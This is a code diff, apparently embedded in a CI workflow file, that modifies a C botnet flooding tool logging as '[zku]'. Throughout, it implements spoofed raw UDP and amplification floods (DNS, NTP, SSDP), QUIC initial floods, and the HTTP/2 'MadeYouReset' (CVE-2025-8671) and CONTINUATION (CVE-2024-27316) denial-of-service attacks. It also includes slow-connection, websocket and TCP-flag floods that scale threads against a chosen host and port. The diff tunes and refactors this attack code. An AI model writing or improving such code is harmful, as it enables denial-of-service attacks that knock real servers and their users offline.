@@ -103,13 +103,12 @@ jobs:
           #define BATCH_PK  48
 
           enum { ST_CONN = 0, ST_TLS = 1, ST_WR = 2, ST_RD = 3 };
-          enum { PL_RAW = 0, PL_RAKNET = 1 };
           enum { BP_STATUS = 1, BP_LOGIN = 2, BP_LEGACY = 3, BP_RAKNET = 4, BP_HTTP = 5,
                  BP_QUERY = 6, BP_POST = 7, BP_TLS = 8, BP_TLS_POST = 9,
                  BP_H2 = 10, BP_H2P = 11, BP_H2C = 12, BP_WS = 13, BP_SLOW = 14, BP_TLSH = 15 };
 
           enum { PK_RAND = 0, PK_RAKNET, PK_RAKOPEN, PK_A2S, PK_A2SCH, PK_DNS, PK_NTP,
-                 PK_SSDP, PK_QUIC, PK_ROTATE, PK_AMP, PK_QUICRAW };
+                 PK_SSDP, PK_QUIC, PK_ROTATE, PK_AMP };
 
           #define S_FRAG    1
           #define S_TINY    2
@@ -128,7 +127,6 @@ jobs:
           static int g_tls = 0;
           static const char *g_vhost = NULL;
           static const char *g_path = "";
-          static int g_ncpu = 1;
           static long long g_rate_full = 0;
           static long long g_ramp_ms = 0;
           static long long g_t0 = 0;
@@ -197,7 +195,7 @@ jobs:
               return (unsigned short)~sum;
           }
 
-          /* full UDP checksum over a real pseudo header: src + dst + 0 + proto + len */
+          /* checksum over a real pseudo header: src + dst + 0 + proto + len */
           static unsigned short udp_csum(const unsigned char *src, uint32_t daddr,
                                          const unsigned char *udp, int ulen)
           {
@@ -446,7 +444,10 @@ jobs:
               if (cap < 1300) return 0;
 
               unsigned char dcid[8], scid[8];
-              for (int i = 0; i < 8; i++) { dcid[i] = (unsigned char)(rnd32(st) >> 24); scid[i] = (unsigned char)(rnd32(st) >> 24); }
+              for (int i = 0; i < 8; i++) {
+                  dcid[i] = (unsigned char)(rnd32(st) >> 24);
+                  scid[i] = (unsigned char)(rnd32(st) >> 24);
+              }
 
               unsigned char secret[32], key[16], iv[12], hp[16];
               if (hkdf(secret, 32, dcid, 8, SALT, 20, NULL, 0, EVP_PKEY_HKDEF_MODE_EXTRACT_ONLY) != 0) return 0;
@@ -457,7 +458,7 @@ jobs:
               unsigned char chlo[512];
               int cl = build_chlo(chlo, host, st);
 
-              unsigned char pl[1400];
+              unsigned char pl[1700];
               int pn = 0;
               pl[pn++] = 0x06;
               pn += varint(pl + pn, 0);
@@ -468,6 +469,7 @@ jobs:
               int want = target < 1200 ? 1200 : target;
               if (want > cap - 40) want = cap - 40;
               int need = want - 8;
+              if (need > (int)sizeof pl) need = (int)sizeof pl;
               while (pn < need) pl[pn++] = 0x00;
 
               int n = 0;
@@ -560,10 +562,9 @@ jobs:
                   memcpy(pay, SSDP_REQ, (size_t)n);
                   return n;
               }
-              case PK_QUIC:
-              case PK_QUICRAW: {
+              case PK_QUIC: {
           #ifndef NO_TLS
-                  if (g_quic_ok && kind == PK_QUIC) {
+                  if (g_quic_ok) {
                       int q = quic_initial(pay, cap, g_vhost ? g_vhost : "localhost",
                                            maxsz > 1200 ? maxsz : 1200, st);
                       if (q > 0) return q;
@@ -735,7 +736,7 @@ jobs:
               long long bytes;
           } wr_t;
 
-          /* writes one IP packet into slot, returns length */
+          /* writes one IP packet into the next slot, returns its length */
           static int one_pkt(wr_t *w, struct sockaddr_in *dst, const unsigned char *dg, int dgoff,
                              int len, int mf, unsigned short ipid, const unsigned char *opt, int optlen,
                              int ttl, const unsigned char *src, unsigned *st)
@@ -856,7 +857,7 @@ jobs:
               int tx = TX_PLAIN;
               int fd = tx_open(&tx);
               if (fd < 0) {
-                  fprintf(stderr, "[zku] no raw tx available — plain udp\n");
+                  fprintf(stderr, "[zku] no raw tx — plain udp\n");
                   return plain_udp_engine(p);
               }
               static const char *nm[] = { "plain", "raw", "af_packet" };
@@ -871,11 +872,10 @@ jobs:
               unsigned st = (unsigned)(pthread_self() & 0xffffffffu) ^ (unsigned)time(NULL);
               int fails = 0, warned = 0;
 
-              /* self test */
+              /* startup self test — proves the tx path actually emits */
               w.slot = 0; w.bytes = 0;
-              int probe = 0;
-              for (int i = 0; i < 8; i++) if (build_one(&w, a, &st) == 0) probe++;
-              if (probe) {
+              for (int i = 0; i < 8; i++) if (build_one(&w, a, &st) != 0) break;
+              if (w.slot) {
                   for (int i = 0; i < w.slot; i++) {
                       iov[i].iov_base = w.mem + (size_t)i * SLOT_SZ;
                       iov[i].iov_len = (size_t)w.lens[i];
@@ -943,9 +943,7 @@ jobs:
               return NULL;
           }
 
-          /* ── classic unspoofed udp (source is the bot, kernel checksum) ── */
-
-          typedef struct { int pkt; struct sockaddr_in dst; int kind; int size; } uarg_t;
+          /* ── classic unspoofed udp: kernel builds checksum, source is the bot ── */
 
           static void *plain_udp_engine(void *p)
           {
@@ -970,7 +968,8 @@ jobs:
                   int len = ax->size;
                   if (len < 1) len = 1;
                   if (len > PAY_MAX) len = PAY_MAX;
-                  int pl = build_payload(buf, PAY_MAX, ax->kind == PK_AMP ? PK_DNS : ax->kind, len, &st);
+                  int kind = (ax->kind == PK_AMP) ? ax->pkind : ax->kind;
+                  int pl = build_payload(buf, PAY_MAX, kind, len, &st);
                   if (pl <= 0) continue;
                   if (!rate_take((long long)UDP_BATCH * pl)) { usleep(200); continue; }
                   for (int i = 0; i < UDP_BATCH; i++) iov[i].iov_len = (size_t)pl;
@@ -1268,8 +1267,6 @@ jobs:
                   SSL_set_tlsext_host_name(s->ssl, a->host);
                   if (a->session) SSL_set_session(s->ssl, a->session);
               }
-          #endif
-          #ifndef NO_TLS
               s->state = (s->ssl ? 2 : 1);
           #else
               (void)is_tls;
@@ -1511,13 +1508,11 @@ jobs:
               int port;
               int tls;
               int post;
-              int mode;
           } h2arg_t;
 
-          enum { HM_RESET = 0, HM_MYR = 1, HM_CONT = 2 };
-
-          /* MadeYouReset: HEADERS (END_HEADERS, no END_STREAM) then WINDOW_UPDATE inc=0,
-             then a second variant with an overflowing increment. Server must RST_STREAM. */
+          /* MadeYouReset (CVE-2025-8671): HEADERS with END_HEADERS and no END_STREAM,
+             then WINDOW_UPDATE with increment 0 or one that overflows 2^31-1.
+             Both are spec-legal and force the SERVER to emit RST_STREAM. */
           static void *myr_thread(void *p)
           {
               h2arg_t *a = (h2arg_t*)p;
@@ -1578,15 +1573,14 @@ jobs:
           }
 
           /* CONTINUATION flood (CVE-2024-27316): HEADERS without END_HEADERS,
-             then endless CONTINUATION frames, never setting END_HEADERS. */
+             then endless CONTINUATION frames, END_HEADERS never set. */
           static void *cont_thread(void *p)
           {
               h2arg_t *a = (h2arg_t*)p;
               unsigned st = (unsigned)(pthread_self() & 0xffffffffu) ^ (unsigned)time(NULL);
               unsigned char buf[17000];
               unsigned char blk[1400];
-              unsigned char pad[16384];
-              for (int i = 0; i < (int)sizeof pad; i++) pad[i] = (unsigned char)('a' + (rnd32(&st) % 26));
+              unsigned char pad[4096];
 
               while (g_run) {
                   if (!rate_take(65536)) { usleep(300); continue; }
@@ -1610,7 +1604,6 @@ jobs:
                   {
                       char path[128];
                       mk_path(path, sizeof path, &st);
-                      /* never INDEXED literal names -> server must buffer them all */
                       int hl = 0;
                       hl += hp_lit(blk + hl, 2, "GET");
                       hl += hp_lit(blk + hl, 6, "https");
@@ -1626,7 +1619,6 @@ jobs:
                       atomic_fetch_add_explicit(&g_bytes, (ull)n, memory_order_relaxed);
 
                       for (int k = 0; k < 512 && g_run; k++) {
-                          /* HPACK literal-without-indexing, brand-new random name */
                           int pn2 = 0;
                           pad[pn2++] = 0x00;
                           pad[pn2++] = 20;
@@ -2198,7 +2190,6 @@ jobs:
 
               int ncpu = (int)sysconf(_SC_NPROCESSORS_ONLN);
               if (ncpu < 1) ncpu = 1;
-              g_ncpu = ncpu;
 
           #ifndef NO_TLS
               g_ctx = SSL_CTX_new(TLS_client_method());
@@ -2232,9 +2223,10 @@ jobs:
               if (!strcmp(mode, "udp")) {
                   int pkt = (argc > 5) ? atoi(argv[5]) : 1400;
                   if (pkt < 1) pkt = 1;
-                  if (pkt > 65507) pkt = 65507;
-                  uarg_t a = { .pkt = pkt, .dst = dst, .kind = PK_RAND, .size = pkt };
-                  spawn_many(plain_udp_engine, &a, ncpu > 200 ? 200 : ncpu, th, &k);
+                  if (pkt > PAY_MAX) pkt = PAY_MAX;
+                  uxarg_t a = { .dst = dst, .strat = 0, .kind = PK_RAND, .size = pkt,
+                                .spread = 0, .pkind = port_kind(port) };
+                  spawn_many(plain_udp_engine, &a, ncpu * 2 > 200 ? 200 : ncpu * 2, th, &k);
                   printf("[zku] udp %s:%d pkt=%d thr=%d dur=%ld\n", host, port, pkt, k, dur);
               }
               else if (!strcmp(mode, "udpf") || !strcmp(mode, "udpo") || !strcmp(mode, "udpm") ||
@@ -2275,7 +2267,7 @@ jobs:
                       a.strat = S_IPID;
                       a.kind = PK_QUIC;
                       a.size = 1200;
-                      a.spread = 1;
+                      a.spread = 0;
                   }
 
                   spawn_many(udp_engine, &a, n, th, &k);
@@ -2298,7 +2290,7 @@ jobs:
                        !strcmp(mode, "myr") || !strcmp(mode, "cont")) {
                   h2arg_t a = { .dst = dst, .host = g_vhost, .port = port,
                                 .tls = !strcmp(mode, "h2c") ? 0 : 1,
-                                .post = !strcmp(mode, "h2p"), .mode = HM_RESET };
+                                .post = !strcmp(mode, "h2p") };
                   int n = ncpu * 2;
                   if (n < 24) n = 24;
                   if (n > 160) n = 160;
@@ -2315,7 +2307,6 @@ jobs:
                   int udponly = (port == 19132 || port == 19133);
                   h2arg_t h2a = { .dst = dst, .host = g_vhost, .port = port, .tls = 1, .post = 0 };
                   h2arg_t h2ca = { .dst = dst, .host = g_vhost, .port = port, .tls = 0, .post = 0 };
-                  h2arg_t myra = { .dst = dst, .host = g_vhost, .port = port, .tls = 1, .post = 0 };
                   barg_t ra = { .dst = dst, .host = g_vhost, .port = port, .strat = BP_RAKNET };
                   barg_t qa = { .dst = dst, .host = g_vhost, .port = port, .strat = BP_QUERY };
                   targ_t ta = { .dst = dst, .flags = 1 };
@@ -2334,15 +2325,15 @@ jobs:
                       if (base > 96) base = 96;
                       if (port == 443 || port == 8443) {
                           spawn_many(h2_thread, &h2a, base, th, &k);
-                          spawn_many(myr_thread, &myra, base / 2, th, &k);
-                          spawn_many(cont_thread, &myra, base / 4, th, &k);
+                          spawn_many(myr_thread, &h2a, base / 2, th, &k);
+                          spawn_many(cont_thread, &h2a, base / 4, th, &k);
                           spawn_many(tls_thread, &h2a, base / 4, th, &k);
                           spawn_many(ws_thread, &h2a, base / 4, th, &k);
                           spawn_many(slow_thread, &h2a, base / 6, th, &k);
                       } else {
                           spawn_many(h2_thread, &h2ca, base, th, &k);
                           spawn_many(h2_thread, &h2a, base / 2, th, &k);
-                          spawn_many(myr_thread, &myra, base / 2, th, &k);
+                          spawn_many(myr_thread, &h2a, base / 2, th, &k);
                           spawn_many(slow_thread, &h2ca, base / 4, th, &k);
                       }
                       spawn_many(tcpflag_thread, &ta, 12, th, &k);
